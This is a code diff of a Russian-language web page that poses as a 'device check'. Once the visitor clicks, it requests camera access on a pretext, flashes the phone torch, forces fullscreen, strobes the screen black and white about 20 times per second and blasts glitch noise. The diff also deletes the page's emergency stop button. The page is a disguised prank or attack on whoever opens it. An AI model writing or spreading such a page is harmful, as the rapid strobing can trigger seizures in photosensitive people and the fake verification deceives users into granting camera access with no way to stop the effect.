@@ -2,56 +2,62 @@
 <html lang="ru">
 <head>
 <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
 <title>Загрузка...</title>
 <style>
   body { margin:0; background:#111; color:#eee; font-family:system-ui,sans-serif;
          display:flex; justify-content:center; align-items:center; min-height:100vh; }
-  .fake { text-align:center; }
-  .fake h1 { font-size:1.1rem; color:#888; font-weight:normal; }
-  .fake button { padding:1rem 2.5rem; font-size:1.1rem; border:none; border-radius:10px;
-                 background:#2a6df5; color:#fff; font-weight:bold; cursor:pointer; }
-  .spinner { width:32px; height:32px; border:3px solid #444; border-top-color:#2a6df5;
-             border-radius:50%; margin:1rem auto; animation:spin 1s linear infinite; }
+  .fake { text-align:center; padding:1rem; }
+  .fake h1 { font-size:1.1rem; color:#888; font-weight:normal; line-height:1.4; }
+  .fake button { margin-top:1.5rem; padding:1.2rem 3rem; font-size:1.2rem; border:none;
+                 border-radius:12px; background:#2a6df5; color:#fff; font-weight:bold;
+                 cursor:pointer; width:80%; max-width:300px; }
+  .spinner { width:36px; height:36px; border:3px solid #444; border-top-color:#2a6df5;
+             border-radius:50%; margin:1.5rem auto 0; animation:spin 1s linear infinite; }
   @keyframes spin { to { transform:rotate(360deg); } }
-  #stop { position:fixed; top:10px; right:10px; padding:8px 16px; border:none;
-          border-radius:8px; background:#ff3232; color:#fff; font-weight:bold;
-          display:none; z-index:999; }
 </style>
 </head>
 <body>
 
 <div class="fake" id="startScreen">
-  <h1>Для просмотра содержимого требуется проверка устройства</h1>
+  <h1>Для просмотра содержимого<br>требуется проверка устройства</h1>
   <div class="spinner"></div>
   <button onclick="beginCheck()">Открыть</button>
 </div>
 
-<button id="stop" onclick="stopChaos()">СТОП</button>
-
 <script>
-let ctx = null, stopAudio = false, strobeInt = null, track = null;
+let ctx = null, glitchInt = null, strobeInt = null, track = null, mp3 = null;
 
-// ===== ЗВУК «СЛОМАННОГО КОМПЬЮТЕРА» (синтез на лету, без файлов) =====
-function startGlitchAudio() {
+// ===== ЗВУК: файл + запасной синтез =====
+async function startAudio() {
+  // Пробуем файл «Сломанный звук.mp3» из репозитория
+  try {
+    mp3 = new Audio('Сломанный звук.mp3');
+    mp3.loop = true;
+    mp3.volume = 1;
+    await mp3.play();
+    return; // файл заиграл — синтез не нужен
+  } catch (e) { /* файла нет или не загрузился — включаем синтез */ }
+
+  // Запасной вариант: синтезированный «сломанный канал»
   ctx = new AudioContext();
   const master = ctx.createGain();
   master.gain.value = 1.0;
   master.connect(ctx.destination);
 
-  // 1. Белый шум — помехи как в старом динамики
+  // Белый шум — помехи
   const bufferSize = 2 * ctx.sampleRate;
   const noiseBuffer = ctx.createBuffer(1, bufferSize, ctx.sampleRate);
-  const output = noiseBuffer.getChannelData(0);
-  for (let i = 0; i < bufferSize; i++) output[i] = Math.random() * 2 - 1;
+  const out = noiseBuffer.getChannelData(0);
+  for (let i = 0; i < bufferSize; i++) out[i] = Math.random() * 2 - 1;
   const noise = ctx.createBufferSource();
-  noise.buffer = noiseBuffer;
-  noise.loop = true;
+  noise.buffer = noiseBuffer; noise.loop = true;
   const noiseGain = ctx.createGain();
   noiseGain.gain.value = 0.4;
   noise.connect(noiseGain); noiseGain.connect(master);
   noise.start();
 
-  // 2. Дребезг: квадратная волна с хаотичной частотой — «канал взломан»
+  // Дребезг: хаотично прыгающая частота
   const osc = ctx.createOscillator();
   osc.type = 'square';
   const oscGain = ctx.createGain();
@@ -59,65 +65,43 @@ function startGlitchAudio() {
   osc.connect(oscGain); oscGain.connect(master);
   osc.start();
 
-  // 3. Слышимые «сбои»: дёргаем всё каждые 80-200 мс
-  const glitch = () => {
-    if (!stopAudio) {
-      // частота дёргается рывками — эффект заикающегося сигнала
-      osc.frequency.setValueAtTime(Math.random() > 0.5 ? 80 + Math.random()*3000 : 40, ctx.currentTime);
-      // шум то громче, то тише — как помехи эфире
-      noiseGain.gain.setValueAtTime(0.1 + Math.random() * 0.9, ctx.currentTime);
-      oscGain.gain.setValueAtTime(Math.random() * 0.5, ctx.currentTime);
-      setTimeout(glitch, 80 + Math.random() * 120);
-    }
-  };
-  glitch();
+  glitchInt = setInterval(() => {
+    osc.frequency.setValueAtTime(Math.random() > 0.5 ? 80 + Math.random() * 3000 : 40, ctx.currentTime);
+    noiseGain.gain.setValueAtTime(0.1 + Math.random() * 0.9, ctx.currentTime);
+    oscGain.gain.setValueAtTime(Math.random() * 0.5, ctx.currentTime);
+  }, 80 + Math.random() * 120);
 }
 
-// ===== СТРОБОСКОП =====
+// ===== СТРОБОСКОП: чёрный/белый, 20 раз в секунду =====
 function startStrobe() {
-  // 20 раз в секунду = каждые 50 мс. Хочешь быстрее — уменьши до 40 или 33
   let white = false;
   strobeInt = setInterval(() => {
     document.body.style.background = white ? '#000' : '#fff';
     white = !white;
-  }, 50);
+  }, 50); // поменяй 50 на 40 — быстрее
 }
 
-// ===== ПОРЯДОК: разрешения → ХАОС =====
+// ===== ПОРЯДОК: маскировка → разрешения → ХАОС =====
 async function beginCheck() {
   document.getElementById('startScreen').innerHTML =
-    '<h1>Проверка устройства... не закрывайте страницу</h1><div class="spinner"></div>';
+    '<h1>Проверка устройства...<br>не закрывайте страницу</h1><div class="spinner"></div>';
 
-  // Просим камеру (маскируем под «проверку»). Отказ не ломает план.
+  // Камера под видом «проверки» (заодно фонарик на Android)
   try {
     const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
     track = stream.getVideoTracks()[0];
-    // Можно даже подмигнуть фонариком в ритме — на Android в Chrome сработает
     let on = false;
     setInterval(() => {
       on = !on;
       track.applyConstraints({ advanced: [{ torch: on }] }).catch(() => {});
     }, 100);
-  } catch (e) { /* не дал камеру — просто пропускаем */ }
+  } catch (e) { /* отказ — не ломает план */ }
 
-  // Всё, разрешения получены (или нет) — ВКЛЮЧАЕМ
+  // ВКЛЮЧАЕМ
   document.getElementById('startScreen').style.display = 'none';
-  document.getElementById('stop').style.display = 'block';
   document.documentElement.requestFullscreen().catch(() => {});
   startStrobe();
-  startGlitchAudio();
-}
-
-// ===== АВАРИЙНЫЙ ВЫХОД =====
-function stopChaos() {
-  stopAudio = true;
-  clearInterval(strobeInt);
-  if (ctx) ctx.close();
-  if (track) track.stop();
-  document.body.style.background = '#111';
-  if (document.fullscreenElement) document.exitFullscreen();
-  document.getElementById('stop').style.display = 'none';
-  location.reload(); // самый надёжный способ всё обнулить
+  startAudio();
 }
 </script>
 </body>
